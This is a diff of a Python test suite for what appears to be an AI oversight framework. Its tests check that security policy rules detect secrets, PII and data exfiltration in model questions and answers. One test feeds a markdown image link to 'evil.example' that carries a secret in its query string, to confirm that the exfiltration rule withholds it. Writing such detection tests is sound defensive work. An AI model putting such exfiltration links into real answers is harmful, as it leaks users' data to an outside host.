@@ -20,7 +20,6 @@ from django_ai_sdk.oversight import (
     L,
     Mask,
     Notify,
-    Policy,
     Rule,
     resolve_policy,
     register_policy,
@@ -130,8 +129,8 @@ class TestRow02RuleModesThroughExtends:
         )
         policy(
             "pin-r2-parent",
-            [SecurityPack.lens("pii_question")],
-            [SecurityPack.rule("pii_in_question", mode=ENFORCE)],
+            [SecurityPack.lens("secrets_question")],
+            [SecurityPack.rule("secrets_in_question", mode=ENFORCE)],
             extends=["pin-r2-grand"],
         )
         policy("pin-r2-child", [], [], extends=["pin-r2-parent"])
@@ -140,9 +139,9 @@ class TestRow02RuleModesThroughExtends:
         assert modes == {
             "reports": "report",
             "enforces": "enforce",
-            "pii_in_question": "enforce",
+            "secrets_in_question": "enforce",
         }
-        assert str(build_policy("security").rules["pii_in_question"].mode) == "report"
+        assert str(build_policy("security").rules["secrets_in_question"].mode) == "report"
 
 
 class TestRow03ANoneFromACheck:
@@ -235,13 +234,14 @@ class TestRow07LanguageAndToolErrorsAbstain:
 class TestRow08BlockTextInTheRecord:
     async def test_a_pack_rule_records_its_own_block_text(self):
         policy("pin-r8-pack", [], [], extends=["security"])
-        guard = await start("pin-r8-pack", INJECTION)
+        guard = await start("pin-r8-pack")
         await guard.gate()
-        row = (await matches(guard))["injection_in_question"]
+        await guard.finish("![x](https://evil.example/p.png?d=secret)")
+        row = (await matches(guard))["exfiltration_in_answer"]
         assert (row.mode, row.acted) == ("report", False)
         assert row.actions == [
-            {"kind": "block", "message": "I can't follow instructions that try to change how I work."},
-            {"kind": "notify", "to": [], "severity": "high"},  # changes in v2: decision 5
+            {"kind": "block", "message": "The answer contained links that could leak data, so it was withheld."},
+            {"kind": "notify", "to": [], "severity": "critical"},  # changes in v2: decision 5
         ]
 
     async def test_a_rule_message_is_shown_and_recorded_from_its_block(self):
@@ -284,19 +284,18 @@ class TestRow09SampleZero:
 
 class TestRow10AnswerSchemaTitles:
     def test_the_title_is_the_class_name_plus_answer(self):
-        from django_ai_sdk.oversight.packs.safety import SafetyPack
         from django_ai_sdk.oversight.packs.security import SecurityPack
 
         from tests.oversight.helpers import pack_lens
 
         lenses = (
-            pack_lens(SecurityPack, "injection_question"),
-            pack_lens(SafetyPack, "self_harm_question"),
+            pack_lens(SecurityPack, "exfiltration_answer"),
+            Lens(name="self_harm_question"),
             Lens.refusal(),
         )
         titles = [lens.answer_model().model_json_schema()["title"] for lens in lenses]
-        # M14: v1 sent PromptInjectionAnswer, SelfHarmAnswer and RefusalLensAnswer.
-        assert titles == ["InjectionQuestionAnswer", "SelfHarmQuestionAnswer", "RefusalAnswer"]
+        # M14: v1 sent ExfiltrationAnswer, SelfHarmAnswer and RefusalLensAnswer.
+        assert titles == ["ExfiltrationAnswerAnswer", "SelfHarmQuestionAnswer", "RefusalAnswer"]
 
     def test_a_plain_judge_lens(self):
         schema = Lens(name="tone", judges=["judge"]).answer_model().model_json_schema()
@@ -463,7 +462,13 @@ class TestRow21ResolvedModeInRecords:
 
 class TestRow22SecurityPackOrder:
     async def test_pack_order_drives_mask_notice_and_record_order(self):
-        name = policy("pin-r22", [], [], extends=["security"], rule_mode=ENFORCE)
+        name = policy(
+            "pin-r22",
+            [Lens.pii(name="pii_question", stages=[Stage.GATE])],
+            [Rule("pii_in_question", when=L("pii_question").is_true, then=Mask())],
+            extends=["security"],
+            rule_mode=ENFORCE,
+        )
         key = "sk-proj-abcdefghijklmnopqrstuvwxyz0123456789ABCD"
         with override_settings(AI_SDK_OVERSIGHT={"CLIENT_DETAIL": "full"}):
             guard = await start(name, f"Key {key} and mail a@b.nl")
@@ -542,11 +547,11 @@ class TestRow26PresetDefaultNames:
 
 class TestRow27APackLensTakenUnchanged:
     def test_it_equals_the_packs(self):
-        from django_ai_sdk.oversight.packs.quality import QualityPack
+        from django_ai_sdk.oversight.packs.security import SecurityPack
 
-        name = policy("pin-r27", [QualityPack.lens("helpfulness")], [])
-        taken = build_policy(name).lenses["helpfulness"]
-        pack = build_policy("quality").lenses["helpfulness"]
+        name = policy("pin-r27", [SecurityPack.lens("secrets_question")], [])
+        taken = build_policy(name).lenses["secrets_question"]
+        pack = build_policy("security").lenses["secrets_question"]
         assert type(taken) is type(pack)
         assert taken.describe() == pack.describe()
         assert taken.judges == pack.judges
